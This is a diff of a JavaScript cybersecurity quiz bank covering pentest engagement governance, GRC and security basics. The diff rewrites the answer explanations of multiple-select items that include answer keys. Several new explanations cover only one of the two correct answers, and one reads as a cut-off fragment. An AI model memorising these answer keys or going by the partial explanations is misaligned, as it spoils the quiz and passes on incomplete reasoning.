     id: 3205, rank: 3, role: "pentest", type: "multiple-select", topic: "Exercise Evidence Handling", difficulty: "EXPERT",
     q: "Which TWO practices apply to evidence from a red team exercise?",
     options: ["Leave them unmanaged, under typical conditions in practice","Keep a timeline of actions","Share it openly across the company, in many situations","Protect the record because it may include sensitive details","Delete records during the exercise"],
-    correct: [1, 3], why: "Control the record.",
+    correct: [1, 3], why: "Keeping a timeline of actions and protecting the record.",
     hint: "Timeline."
   },
   {
     id: 3206, rank: 3, role: "pentest", type: "multiple-select", topic: "Exercise Cleanup", difficulty: "EXPERT",
     q: "Which TWO tasks should complete an engagement?",
     options: ["Delete the client's logs, in most organisations","Assume nothing was changed, as a general rule","Leave test accounts for later","Remove any test accounts and artefacts","Confirm with the client that cleanup is complete"],
-    correct: [3, 4], why: "Leave systems as found.",
+    correct: [3, 4], why: "Removing test accounts and artefacts.",
     hint: "Clean up."
   },
   {
     id: 3207, rank: 4, role: "pentest", type: "multiple-select", topic: "Testing Programme Strategy", difficulty: "EXPERT",
     q: "Which TWO elements make up a mature testing strategy?",
     options: ["Clear ownership of remediation","No link to business risk","One annual test only, as a general rule","Coverage based on risk and change","The same test for every system"],
-    correct: [0, 3], why: "Strategy is risk-led.",
+    correct: [0, 3], why: "A mature strategy bases coverage on risk.",
     hint: "Risk and owner."
   },
   {
     id: 3208, rank: 4, role: "pentest", type: "multiple-select", topic: "Tester Independence", difficulty: "EXPERT",
     q: "Which TWO measures protect the independence of a test provider?",
     options: ["Let the system owner edit findings","Use the same person to fix and verify, as a general rule","Declare conflicts of interest","Hide commercial ties","Avoid testing systems the same team built or manages"],
-    correct: [2, 4], why: "Independence supports trust.",
+    correct: [2, 4], why: "Avoiding testing systems the same team built or manages.",
     hint: "Independence."
   },
   {
     id: 3209, rank: 4, role: "pentest", type: "multiple-select", topic: "Threat-Led Frameworks", difficulty: "EXPERT",
     q: "Which TWO features are typical of threat-led testing frameworks for regulated firms?",
     options: ["Public disclosure of results, in most environments","Use of threat intelligence to design scenarios","Random testing with no scope, in practice","No involvement of the regulator or sponsor","Oversight by a control group, as a general rule"],
-    correct: [1, 4], why: "Structured and governed.",
+    correct: [1, 4], why: "Threat-led frameworks use threat intelligence to design scenarios.",
     hint: "Intelligence."
   },
   {
     id: 3210, rank: 4, role: "pentest", type: "multiple-select", topic: "Tester Quality Assurance", difficulty: "EXPERT",
     q: "Which TWO checks help assure the quality of testers?",
     options: ["Relevant certifications and experience","Review of sample reports and methodology","Verbal promises, in many situations","Unlimited access rights, in most environments","Lowest price only"],
-    correct: [0, 1], why: "Quality needs evidence.",
+    correct: [0, 1], why: "Relevant certifications and experience.",
     hint: "Skills."
   },
   {
     id: 3211, rank: 4, role: "pentest", type: "multiple-select", topic: "Bug Bounty Versus Tests", difficulty: "EXPERT",
     q: "Which TWO statements compare bug bounties with penetration tests?",
     options: ["Bounties need no rules, as is common in many organisations","Both are identical","Tests cannot find any issues, as is common in many organisations","Tests are scoped and scheduled with defined methods","Bounties use many independent researchers on a rolling basis"],
-    correct: [3, 4], why: "They are complementary.",
+    correct: [3, 4], why: "Bounties use many independent researchers on a rolling basis.",
     hint: "Complementary."
   },
   {
     id: 3212, rank: 4, role: "pentest", type: "multiple-select", topic: "Disclosure Policy", difficulty: "EXPERT",
     q: "Which TWO elements belong in a vulnerability disclosure policy?",
     options: ["How to report an issue safely","A promise to ignore reports, in many situations","What response times to expect, in most cases","Legal threats against all researchers, as a rule","A request to keep reports secret from the vendor"],
-    correct: [0, 2], why: "Clear reporting channels.",
+    correct: [0, 2], why: "A disclosure policy explains how to report an issue safely.",
     hint: "Report and response."
   },
   {
     id: 3213, rank: 4, role: "pentest", type: "multiple-select", topic: "Contract Liability Terms", difficulty: "EXPERT",
     q: "Which TWO terms should a testing contract cover?",
     options: ["Authorisation and scope, as a rule","No limits on actions, in many situations","An oral agreement only, as a rule","No confidentiality","Liability and insurance arrangements"],
-    correct: [0, 4], why: "Contracts manage risk.",
+    correct: [0, 4], why: "A testing contract should cover authorisation.",
     hint: "Scope and liability."
   },
   {
     id: 3214, rank: 4, role: "pentest", type: "multiple-select", topic: "Ethical Standards", difficulty: "EXPERT",
     q: "Which TWO behaviours reflect ethical testing practice?",
     options: ["Test other clients with the same access","Downplay issues on request","Report findings honestly even when unwelcome","Hold findings to extract more work, as a rule","Stay within authorised scope, in practice"],
-    correct: [2, 4], why: "Integrity matters.",
+    correct: [2, 4], why: "Staying within authorised scope and reporting findings honestly.",
     hint: "Honest."
   },
   {
     id: 3215, rank: 4, role: "pentest", type: "multiple-select", topic: "Remediation SLAs", difficulty: "EXPERT",
     q: "Which TWO practices make remediation SLAs useful?",
     options: ["Allow silent extensions, in practice","Track and report breaches of the SLA","Use the same deadline for all findings, as a rule","Tie deadlines to risk rating, as a rule","Measure only the number of findings"],
-    correct: [1, 3], why: "SLAs need teeth.",
+    correct: [1, 3], why: "Deadlines tied to risk rating, and tracking.",
     hint: "Risk-based."
   },
   {
     id: 3216, rank: 4, role: "pentest", type: "multiple-select", topic: "Aggregating Findings Across Tests", difficulty: "EXPERT",
     q: "Which TWO insights come from aggregating findings across many tests?",
     options: ["Recurring root causes, in most organisations","Teams or technologies with repeated weaknesses","The cheapest vendor, although exceptions can occur","The name of the best tester","A single guaranteed future incident"],
-    correct: [0, 1], why: "Trends guide investment.",
+    correct: [0, 1], why: "Aggregation reveals recurring root causes.",
     hint: "Patterns."
   },
   {
     id: 3217, rank: 4, role: "pentest", type: "multiple-select", topic: "Communicating Testing Results to Executives", difficulty: "EXPERT",
     q: "Which TWO approaches help executives act on results?",
     options: ["List all technical details","Present clear decisions and options, as a rule","Link findings to business services","Avoid timelines, as a general rule","Use alarming language without evidence"],
-    correct: [1, 2], why: "Executives need clarity.",
+    correct: [1, 2], why: "Linking findings to business services.",
     hint: "Decisions."
   },
   {
     id: 3218, rank: 4, role: "pentest", type: "multiple-select", topic: "Testing and Change Management", difficulty: "EXPERT",
     q: "Which TWO practices link testing to change management?",
     options: ["Test only after incidents, in most environments","Allow urgent changes without any review","Trigger retests after major changes","Include security tests in release criteria","Avoid sharing results with change boards"],
-    correct: [2, 3], why: "Test at the right time.",
+    correct: [2, 3], why: "Triggering retests after major changes and including security tests in release criteria tie testing to change.",
     hint: "Change."
   },
   {
     id: 3219, rank: 4, role: "pentest", type: "multiple-select", topic: "Measuring Residual Exposure", difficulty: "EXPERT",
     q: "Which TWO actions keep leadership informed about accepted findings?",
     options: ["Remove accepted risks from reports, in practice","Report accepted risks that remain open, as a rule","Store risks in individual notes, as a general rule","Accept without owners, although exceptions can occur","Maintain a register with owners and review dates"],
-    correct: [1, 4], why: "Transparency.",
+    correct: [1, 4], why: "A register with owners and review dates and reporting open accepted risks keep leaders informed.",
     hint: "Register."
   },
   {
     id: 3220, rank: 4, role: "pentest", type: "multiple-select", topic: "Building Internal Testing Capability", difficulty: "EXPERT",
     q: "Which TWO controls apply to an internal offensive team?",
     options: ["Written authorisation and oversight, as a rule","Unlimited access for experimentation","No separation from system owners","Logging of activity, in practice","Secrecy from audit, in most cases"],
-    correct: [0, 3], why: "Governance applies internally.",
+    correct: [0, 3], why: "An internal offensive team needs written authorisation.",
     hint: "Oversight."
   },
   {
@@ -23201,35 +23201,35 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3222, rank: 0, role: "grc", type: "multiple-select", topic: "Risk Register Fields", difficulty: "BEGINNER",
     q: "Which TWO fields are normally in a risk register?",
     options: ["The auditor's lunch order, as a rule","Risk owner, in most cases","The CEO's holiday dates","Likelihood and impact rating","The colour of the logo"],
-    correct: [1, 3], why: "Registers track ownership and rating.",
+    correct: [1, 3], why: "A risk register records the risk owner and the likelihood and impact rating.",
     hint: "Owner and rating."
   },
   {
     id: 3223, rank: 0, role: "grc", type: "multiple-select", topic: "Administrative Controls", difficulty: "BEGINNER",
     q: "Which TWO are administrative controls?",
     options: ["A firewall rule, in most cases","A badge reader","Acceptable use policy","Security awareness training","Disk encryption"],
-    correct: [2, 3], why: "Administrative controls are policies and people processes.",
+    correct: [2, 3], why: "Awareness training and an acceptable use policy shape behaviour through rules and people.",
     hint: "Policy and people."
   },
   {
     id: 3224, rank: 0, role: "grc", type: "multiple-select", topic: "Privacy Notice Elements", difficulty: "BEGINNER",
     q: "Which TWO items should a privacy notice explain?",
     options: ["The servers' serial numbers","Why personal data is collected","The company's internal passwords","The names of employees' relatives","How long it is kept, in most cases"],
-    correct: [1, 4], why: "Notices give transparency.",
+    correct: [1, 4], why: "A privacy notice explains why personal data is collected and how long it is kept, giving transparency.",
     hint: "Why and how long."
   },
   {
     id: 3225, rank: 0, role: "grc", type: "multiple-select", topic: "Separation of Duties (Select Two)", difficulty: "BEGINNER",
     q: "Which TWO examples show separation of duties?",
     options: ["The person who requests a payment is not the person who approves it","One person raises, approves and pays invoices","Everyone shares one login, under typical conditions in practice","One administrator controls all review steps","Different people write and deploy critical code changes"],
-    correct: [0, 4], why: "Splitting tasks reduces fraud risk.",
+    correct: [0, 4], why: "Splitting request and approval, and writing.",
     hint: "Different people."
   },
   {
     id: 3226, rank: 0, role: "grc", type: "multiple-select", topic: "Data Owner Duties", difficulty: "BEGINNER",
     q: "Which TWO duties belong to a data owner?",
     options: ["Install every server patch personally","Run the data centre cooling, in most environments","Write antivirus signatures, as a general rule","Decide who may access the data","Accept accountability for its protection level"],
-    correct: [3, 4], why: "Owners are accountable.",
+    correct: [3, 4], why: "A data owner decides who may access the data.",
     hint: "Accountable."
   },
   {
@@ -23250,7 +23250,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3229, rank: 0, role: "grc", type: "multiple-select", topic: "Acceptable Use Content", difficulty: "BEGINNER",
     q: "Which TWO items usually belong in an acceptable use policy?",
     options: ["Consequences for misuse, as a general rule","Rules on personal use of company systems","A vendor price list","The CEO's biography","Network cable colours, in most cases"],
-    correct: [0, 1], why: "AUPs set expectations.",
+    correct: [0, 1], why: "An acceptable use policy sets rules for personal use of company systems.",
     hint: "Rules."
   },
   {
@@ -23278,7 +23278,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3233, rank: 0, role: "grc", type: "multiple-select", topic: "Data Protection Officer Role", difficulty: "BEGINNER",
     q: "Which TWO tasks fit a data protection officer?",
     options: ["Act as a contact for regulators and individuals","Install operating systems","Replace all IT staff, under typical conditions","Advise on data protection obligations, as a rule","Write malware signatures"],
-    correct: [0, 3], why: "DPOs advise and liaise.",
+    correct: [0, 3], why: "A DPO advises on data protection obligations.",
     hint: "Advise."
   },
   {
@@ -23293,7 +23293,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3235, rank: 1, role: "grc", type: "multiple-select", topic: "Risk Treatment Examples", difficulty: "INTERMEDIATE",
     q: "Which TWO pairings of action and treatment are correct?",
     options: ["Training staff is transfer, as a general rule","Buying insurance to cover a loss is transfer, as a rule","Adding a firewall rule is acceptance","Stopping a risky activity is avoidance","Ignoring a risk deliberately is mitigation"],
-    correct: [1, 3], why: "Avoid, transfer, mitigate, accept.",
+    correct: [1, 3], why: "Stopping a risky activity is avoidance and insurance is transfer.",
     hint: "Four options."
   },
   {
@@ -23307,14 +23307,14 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3237, rank: 1, role: "grc", type: "multiple-select", topic: "Audit Sampling Reasons", difficulty: "INTERMEDIATE",
     q: "Which TWO are reasons auditors sample records?",
     options: ["Sampling avoids evidence, in most cases","A sample can support a reasonable conclusion","Testing everything is often impractical","Sampling proves every record is correct","Sampling is illegal, although exceptions can occur"],
-    correct: [1, 2], why: "Sampling balances effort and assurance.",
+    correct: [1, 2], why: "Testing everything is often impractical.",
     hint: "Practical."
   },
   {
     id: 3238, rank: 1, role: "grc", type: "multiple-select", topic: "Supplier Due Diligence", difficulty: "INTERMEDIATE",
     q: "Which TWO activities form supplier due diligence?",
     options: ["Use the same review for every supplier, as a rule","Accept verbal assurance, as is common in many organisations","Skip contracts","Review the supplier's security questionnaire responses","Match depth of review to data sensitivity, as a rule"],
-    correct: [3, 4], why: "Proportionate checks.",
+    correct: [3, 4], why: "Reviewing questionnaire responses and matching depth to data sensitivity gives proportionate assurance.",
     hint: "Proportionate."
   },
   {
@@ -23335,7 +23335,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3241, rank: 1, role: "grc", type: "multiple-select", topic: "Key Risk Indicators", difficulty: "INTERMEDIATE",
     q: "Which TWO are good qualities of a key risk indicator?",
     options: ["It signals change in risk exposure","It is chosen at random","It is impossible to measure","It can be measured regularly","It never changes, as a general rule"],
-    correct: [0, 3], why: "KRIs must be measurable.",
+    correct: [0, 3], why: "A KRI should signal change in risk exposure and be measurable regularly.",
     hint: "Measurable."
   },
   {
@@ -23349,7 +23349,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3243, rank: 1, role: "grc", type: "multiple-select", topic: "Audit Evidence Quality", difficulty: "INTERMEDIATE",
     q: "Which TWO types of evidence are generally stronger?",
     options: ["Screenshots with no date","Verbal statements only, although exceptions can occur","Documents the auditee edited, in most cases","Evidence obtained by the auditor independently","Evidence produced directly by systems, as a rule"],
-    correct: [3, 4], why: "Independent system evidence is more reliable.",
+    correct: [3, 4], why: "Evidence produced directly by systems.",
     hint: "Independent."
   },
   {
@@ -23363,7 +23363,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3245, rank: 1, role: "grc", type: "multiple-select", topic: "Inventory and Risk", difficulty: "INTERMEDIATE",
     q: "Which TWO reasons show why asset inventory matters for risk management?",
     options: ["It removes the need for patching","It is only for finance, in most organisations","It helps assign owners, in most environments","You cannot protect what you do not know exists","It guarantees compliance, as a general rule"],
-    correct: [2, 3], why: "Inventory supports control.",
+    correct: [2, 3], why: "You cannot protect what you do not know exists.",
     hint: "Know assets."
   },
   {
@@ -23371,21 +23371,21 @@ window.CYBERQUIZ_QUESTIONS = [
     exhibit: "Group Assigned Completed\nStaff 400 372\nManagers 60 59\nContractors 80 41\nTarget: 95%",
     q: "Using this training report, which TWO conclusions are supported?",
     options: ["Completion meets the target, as a rule","Contractors have the lowest completion, as a rule","Completion is below the 95% target","All departments are fully complete","No contractor was trained"],
-    correct: [1, 2], why: "Read the figures.",
+    correct: [1, 2], why: "Completion is 372 of 400 staff and 41 of 80 contractors.",
     hint: "Compare."
   },
   {
     id: 3247, rank: 1, role: "grc", type: "multiple-select", topic: "DPIA Triggers", difficulty: "INTERMEDIATE",
     q: "Which TWO situations typically call for a data protection impact assessment?",
     options: ["Replacing office chairs, under typical conditions","New technology likely to affect individuals' privacy, as a rule","Changing printer paper, although exceptions can occur","Large-scale processing of sensitive data","Updating the staff handbook layout, as a general rule"],
-    correct: [1, 3], why: "High-risk processing needs assessment.",
+    correct: [1, 3], why: "Large-scale processing of sensitive data.",
     hint: "High risk."
   },
   {
     id: 3248, rank: 1, role: "grc", type: "multiple-select", topic: "Contract Versus Policy", difficulty: "INTERMEDIATE",
     q: "Contract Versus Policy: Which TWO statements are correct?",
     options: ["A contract is binding between parties","A contract is optional, under typical conditions","A policy is written by a regulator only","A policy replaces law","A policy applies to staff as an internal rule"],
-    correct: [0, 4], why: "Different documents serve different purposes.",
+    correct: [0, 4], why: "A contract binds the parties and a policy is an internal rule for staff.",
     hint: "Binding."
   },
   {
@@ -23428,49 +23428,49 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3254, rank: 2, role: "grc", type: "multiple-select", topic: "Audit Evidence Over Time", difficulty: "ADVANCED",
     q: "Which TWO items show a control operated through the review period?",
     options: ["A policy written last week","A verbal confirmation only, as a rule","Samples from different months","A single screenshot from yesterday","Dated logs covering the full period, as a rule"],
-    correct: [2, 4], why: "Evidence must cover the period.",
+    correct: [2, 4], why: "Dated logs covering the full period.",
     hint: "Period."
   },
   {
     id: 3255, rank: 2, role: "grc", type: "multiple-select", topic: "Quantitative Risk Terms", difficulty: "ADVANCED",
     q: "Quantitative Risk Terms: Which TWO statements are correct?",
     options: ["ALE equals SLE multiplied by ARO","ALE is the probability of an event","SLE is the annual rate, in many situations","ARO is the cost of a control, in most cases","SLE represents expected loss from one event, as a rule"],
-    correct: [0, 4], why: "Standard definitions.",
+    correct: [0, 4], why: "ALE is SLE multiplied by ARO and SLE is the expected loss from one event.",
     hint: "Multiply."
   },
   {
     id: 3256, rank: 2, role: "grc", type: "multiple-select", topic: "Questionnaire Types", difficulty: "ADVANCED",
     q: "Which TWO are common supplier assessment questionnaires?",
     options: ["CAIQ","PING, as a rule","SIG","DHCP","SNMP"],
-    correct: [0, 2], why: "Both are assessment questionnaires.",
+    correct: [0, 2], why: "SIG and CAIQ are supplier and cloud assessment questionnaires.",
     hint: "Questionnaires."
   },
   {
     id: 3257, rank: 2, role: "grc", type: "multiple-select", topic: "Policy Review Cycle (Select Two)", difficulty: "ADVANCED",
     q: "Which TWO practices keep policies current?",
     options: ["Let anyone edit them silently","Scheduled reviews with named owners","Updates after major changes or incidents","Leave them unchanged for ten years","Review only after fines"],
-    correct: [1, 2], why: "Policies need maintenance.",
+    correct: [1, 2], why: "Scheduled reviews with named owners and updates after major changes or incidents keep policies current.",
     hint: "Review."
   },
   {
     id: 3258, rank: 2, role: "grc", type: "multiple-select", topic: "Control Testing Types (Select Two)", difficulty: "ADVANCED",
     q: "Which TWO are common ways to test a control?",
     options: ["Rely on a vendor brochure","Observe the control operating","Ask staff to guess","Skip testing","Inspect configuration or records"],
-    correct: [1, 4], why: "Testing needs evidence.",
+    correct: [1, 4], why: "Inspecting configuration or records.",
     hint: "Inspect."
   },
   {
     id: 3259, rank: 2, role: "grc", type: "multiple-select", topic: "Incident Reporting Governance", difficulty: "ADVANCED",
     q: "Which TWO elements support incident reporting governance?",
     options: ["No definitions","Informal chats only, in practice","Named decision makers, as a rule","Defined reporting thresholds","Decisions by whoever is available"],
-    correct: [2, 3], why: "Clear thresholds and roles.",
+    correct: [2, 3], why: "Defined reporting thresholds and named decision makers make reporting consistent.",
     hint: "Roles."
   },
   {
     id: 3260, rank: 2, role: "grc", type: "multiple-select", topic: "Records of Processing (Select Two)", difficulty: "ADVANCED",
     q: "Which TWO items can appear in a record of processing activities?",
     options: ["Employee shoe size, as a rule","Categories of personal data","Staff lunch preferences","Purposes of processing","Server colour, in practice"],
-    correct: [1, 3], why: "Records document processing.",
+    correct: [1, 3], why: "Records of processing include purposes.",
     hint: "Purpose."
   },
   {
@@ -23484,21 +23484,21 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3262, rank: 2, role: "grc", type: "multiple-select", topic: "Vendor Risk Tiering (Select Two)", difficulty: "ADVANCED",
     q: "Which TWO factors place a vendor in a higher risk tier?",
     options: ["A short contract","A local office","Access to sensitive data","Critical role in a key service","Low spend, as a general rule"],
-    correct: [2, 3], why: "Tiers reflect impact.",
+    correct: [2, 3], why: "Access to sensitive data and a critical role in a key service place a vendor in a higher tier.",
     hint: "Data and criticality."
   },
   {
     id: 3263, rank: 3, role: "grc", type: "multiple-select", topic: "Enterprise Risk Alignment", difficulty: "EXPERT",
     q: "Which TWO practices help compare cyber risk with other enterprise risks?",
     options: ["Express impact in business terms","Use the common risk scale","Avoid ratings, in most organisations","Use technical severity scores only","Keep cyber risk in a separate language"],
-    correct: [0, 1], why: "Common language supports decisions.",
+    correct: [0, 1], why: "Using the common risk scale and expressing impact in business terms let cyber risk be compared with other risks.",
     hint: "Common scale."
   },
   {
     id: 3264, rank: 3, role: "grc", type: "multiple-select", topic: "Assurance Mapping Benefits", difficulty: "EXPERT",
     q: "Which TWO benefits come from assurance mapping?",
     options: ["Reveals gaps and overlaps","Removes all risk","Shows who covers each risk, as a rule","Hides coverage, as a rule","Replaces audits, as a rule"],
-    correct: [0, 2], why: "Assurance mapping clarifies coverage.",
+    correct: [0, 2], why: "Assurance mapping shows who covers each risk.",
     hint: "Gaps."
   },
   {
@@ -23513,21 +23513,21 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3266, rank: 3, role: "grc", type: "multiple-select", topic: "Control Library Benefits", difficulty: "EXPERT",
     q: "Which TWO benefits come from a unified control library mapped to frameworks?",
     options: ["Elimination of risk","Consistent evidence across audits","Automatic compliance, as a rule","No need for owners, in most cases","Less duplicated testing, as a rule"],
-    correct: [1, 4], why: "One control can serve many requirements.",
+    correct: [1, 4], why: "A unified library mapped to frameworks reduces duplicated testing.",
     hint: "Reuse."
   },
   {
     id: 3267, rank: 3, role: "grc", type: "multiple-select", topic: "Continuous Control Monitoring (Select Two)", difficulty: "EXPERT",
     q: "Which TWO statements about continuous control monitoring are correct?",
     options: ["It removes risk, as a general rule","It finds control failures sooner","It complements independent assurance, as a rule","It makes audit unnecessary, as a rule","It needs no data"],
-    correct: [1, 2], why: "Monitoring complements audit.",
+    correct: [1, 2], why: "Continuous monitoring finds control failures sooner and complements independent assurance.",
     hint: "Sooner."
   },
   {
     id: 3268, rank: 3, role: "grc", type: "multiple-select", topic: "Positive Security Culture Signals", difficulty: "EXPERT",
     q: "Which TWO signals suggest a healthy security culture?",
     options: ["Staff report mistakes early","Staff avoid the security team","Only compliance staff care","Incidents are hidden","Managers discuss risk openly"],
-    correct: [0, 4], why: "Openness shows trust.",
+    correct: [0, 4], why: "Staff reporting mistakes early and managers discussing risk openly show trust.",
     hint: "Open."
   },
   {
@@ -23541,21 +23541,21 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3270, rank: 3, role: "grc", type: "multiple-select", topic: "Regulatory Mapping (Select Two)", difficulty: "EXPERT",
     q: "Which TWO steps help manage overlapping regulations?",
     options: ["Ignore overlaps","Delete evidence, in most cases","Agree one owner per requirement, as a rule","Treat each regulation separately","Map requirements to controls"],
-    correct: [2, 4], why: "Mapping reduces duplication.",
+    correct: [2, 4], why: "Mapping requirements to controls and agreeing one owner per requirement reduce duplication.",
     hint: "Map."
   },
   {
     id: 3271, rank: 3, role: "grc", type: "multiple-select", topic: "Third-Party Monitoring", difficulty: "EXPERT",
     q: "Which TWO activities form ongoing third-party monitoring?",
     options: ["Tracking incidents affecting the supplier","Assess once and never again, in most cases","Rely on verbal comfort, in many situations","Review of assurance reports and certifications","Ignore news about the supplier, in practice"],
-    correct: [0, 3], why: "Ongoing oversight.",
+    correct: [0, 3], why: "Reviewing assurance reports and certifications.",
     hint: "Ongoing."
   },
   {
     id: 3272, rank: 3, role: "grc", type: "multiple-select", topic: "Control Failure Handling", difficulty: "EXPERT",
     q: "Which TWO steps follow a failed control test?",
     options: ["Raise an issue with an owner and date","Assess the risk during the gap, as a rule","Remove the control, as a general rule","Retest until it passes without fixing","Hide the result, in most environments"],
-    correct: [0, 1], why: "Failures need remediation.",
+    correct: [0, 1], why: "A failed control test needs an issue with an owner.",
     hint: "Owner."
   },
   {
@@ -23569,14 +23569,14 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3274, rank: 3, role: "grc", type: "multiple-select", topic: "Policy Awareness Measurement", difficulty: "EXPERT",
     q: "Which TWO measures show policy awareness?",
     options: ["Font size, in many situations","Number of emails sent, as a rule","Quiz or attestation results","Reduced policy-related incidents, as a rule","Pages in the policy"],
-    correct: [2, 3], why: "Measure understanding.",
+    correct: [2, 3], why: "Quiz or attestation results and fewer policy-related incidents show understanding.",
     hint: "Quiz."
   },
   {
     id: 3275, rank: 3, role: "grc", type: "multiple-select", topic: "Integrated Risk Management Benefits", difficulty: "EXPERT",
     q: "Which TWO benefits come from integrated risk management?",
     options: ["Removes the need for risk owners, as a rule","Avoids reporting, in practice","Guarantees no loss, as a rule","One view of risk across functions","Less duplicated assessment effort"],
-    correct: [3, 4], why: "Integration reduces silos.",
+    correct: [3, 4], why: "Integration gives one view of risk across functions.",
     hint: "One view."
   },
   {
@@ -23590,7 +23590,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3277, rank: 4, role: "grc", type: "multiple-select", topic: "Board Cyber Oversight (Select Two)", difficulty: "EXPERT",
     q: "Which TWO responsibilities belong to a board in cyber governance?",
     options: ["Install patches, although exceptions can occur","Oversee management's strategy and performance","Review every log","Set risk appetite, although exceptions can occur","Configure firewalls, in most organisations"],
-    correct: [1, 3], why: "Boards oversee.",
+    correct: [1, 3], why: "A board sets risk appetite and oversees management's strategy and performance.",
     hint: "Oversight."
   },
   {
@@ -23598,28 +23598,28 @@ window.CYBERQUIZ_QUESTIONS = [
     exhibit: "Risk Inherent Residual Appetite\nRansomware on core ERP Very high High Medium\nPhishing High Medium Medium",
     q: "Which TWO actions fit a risk with residual rating above appetite?",
     options: ["Escalate for a senior decision","Delete the risk, in practice","Accept silently","Reduce the appetite statement, as a rule","Plan further treatment"],
-    correct: [0, 4], why: "Above appetite needs a decision.",
+    correct: [0, 4], why: "Ransomware on the core ERP has a High residual rating above Medium appetite.",
     hint: "Escalate."
   },
   {
     id: 3279, rank: 4, role: "grc", type: "multiple-select", topic: "Audit Integrity Under Pressure", difficulty: "EXPERT",
     q: "Which TWO responses are appropriate if asked to soften a supported finding?",
     options: ["Downgrade it quietly","Maintain the rating supported by evidence","Move it to an appendix without agreement, as a rule","Delete the evidence","Escalate through proper channels, as a rule"],
-    correct: [1, 4], why: "Integrity matters.",
+    correct: [1, 4], why: "A finding supported by evidence should keep its rating.",
     hint: "Evidence."
   },
   {
     id: 3280, rank: 4, role: "grc", type: "multiple-select", topic: "Operational Resilience Steps", difficulty: "EXPERT",
     q: "Which TWO steps support operational resilience?",
     options: ["Map important business services, as a rule","Focus only on technology assets","Set and test impact tolerances, as a rule","Avoid third-party dependencies in the map, as a rule","Skip scenario testing"],
-    correct: [0, 2], why: "Resilience focuses on services.",
+    correct: [0, 2], why: "Mapping important business services and setting and testing impact tolerances focus resilience on what matters.",
     hint: "Map."
   },
   {
     id: 3281, rank: 4, role: "grc", type: "multiple-select", topic: "Conflicting Regulations", difficulty: "EXPERT",
     q: "Which TWO actions help when two regulations appear to conflict?",
     options: ["Document the chosen approach and rationale, as a rule","Ask the auditor to decide","Ignore both, although exceptions can occur","Choose the cheaper option silently, as a rule","Obtain legal advice, in most organisations"],
-    correct: [0, 4], why: "Document and advise.",
+    correct: [0, 4], why: "Obtaining legal advice and documenting the chosen approach.",
     hint: "Legal."
   },
   {
@@ -23633,21 +23633,21 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3283, rank: 4, role: "grc", type: "multiple-select", topic: "Digital Regulation Awareness", difficulty: "EXPERT",
     q: "Which TWO regulations relate to digital resilience or network security in the EU?",
     options: ["DORA, as a rule","HIPAA","CCPA","NIS2","SOX"],
-    correct: [0, 3], why: "Both are EU instruments.",
+    correct: [0, 3], why: "DORA and NIS2 are EU instruments on digital resilience.",
     hint: "EU."
   },
   {
     id: 3284, rank: 4, role: "grc", type: "multiple-select", topic: "Risk Culture Leadership", difficulty: "EXPERT",
     q: "Which TWO leader behaviours reinforce good risk culture?",
     options: ["Model compliance with controls, as a rule","Exempt themselves from rules","Reward early reporting","Avoid discussing risk, as a rule","Punish bad news, in most cases"],
-    correct: [0, 2], why: "Leaders set tone.",
+    correct: [0, 2], why: "Leaders who follow controls and reward early reporting set a good risk culture.",
     hint: "Tone."
   },
   {
     id: 3285, rank: 4, role: "grc", type: "multiple-select", topic: "Insurance and Risk", difficulty: "EXPERT",
     q: "Insurance and Risk: Which TWO statements about cyber insurance are correct?",
     options: ["It covers all losses, under typical conditions","It replaces controls","It does not remove the underlying risk","It can transfer part of the financial impact, as a rule","It guarantees payment, in most organisations"],
-    correct: [2, 3], why: "Insurance complements controls.",
+    correct: [2, 3], why: "Insurance can transfer part of the financial impact but does not remove the underlying risk.",
     hint: "Transfer."
   },
   {
@@ -23668,7 +23668,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3288, rank: 4, role: "grc", type: "multiple-select", topic: "Strategic Risk Reporting", difficulty: "EXPERT",
     q: "Which TWO practices make strategic risk reports credible?",
     options: ["Present single precise numbers only","State assumptions and data quality","Avoid comparison to appetite, as a rule","Hide methods","Show uncertainty ranges, as a rule"],
-    correct: [1, 4], why: "Honest reporting.",
+    correct: [1, 4], why: "Stating assumptions and data quality.",
     hint: "Assumptions."
   },
   {
@@ -23689,35 +23689,35 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3291, rank: 0, role: "security-engineering", type: "multiple-select", topic: "Failing Closed (Select Two)", difficulty: "BEGINNER",
     q: "Which TWO statements about fail-closed behaviour are correct?",
     options: ["It grants access when a component fails, as a general rule","It denies access when a security component fails","It favours security over availability in that situation","It ignores errors, as is common in many organisations","It disables logging, as is common in many organisations"],
-    correct: [1, 2], why: "Fail closed is secure by default.",
+    correct: [1, 2], why: "Fail closed denies access when a security component fails.",
     hint: "Deny."
   },
   {
     id: 3292, rank: 0, role: "security-engineering", type: "multiple-select", topic: "Least Privilege Practice", difficulty: "BEGINNER",
     q: "Which TWO practices reflect least privilege?",
     options: ["Give each role only the permissions it needs, as a rule","Share one account","Remove access that is no longer required","Give every developer production admin, as a rule","Keep temporary access forever"],
-    correct: [0, 2], why: "Minimise rights.",
+    correct: [0, 2], why: "Giving each role only the permissions it needs.",
     hint: "Needed."
   },
   {
     id: 3293, rank: 0, role: "security-engineering", type: "multiple-select", topic: "Password Storage Basics", difficulty: "BEGINNER",
     q: "Which TWO are correct about storing passwords?",
     options: ["Base64 them","Never store them in plain text","Store them encrypted next to the key, as a rule","Use a salted hash, as a general rule","Use a fast unsalted hash"],
-    correct: [1, 3], why: "Hash with salt.",
+    correct: [1, 3], why: "Passwords should be stored as a salted hash.",
     hint: "Salt."
   },
   {
     id: 3294, rank: 0, role: "security-engineering", type: "multiple-select", topic: "Patching Discipline", difficulty: "BEGINNER",
     q: "Which TWO practices support timely patching?",
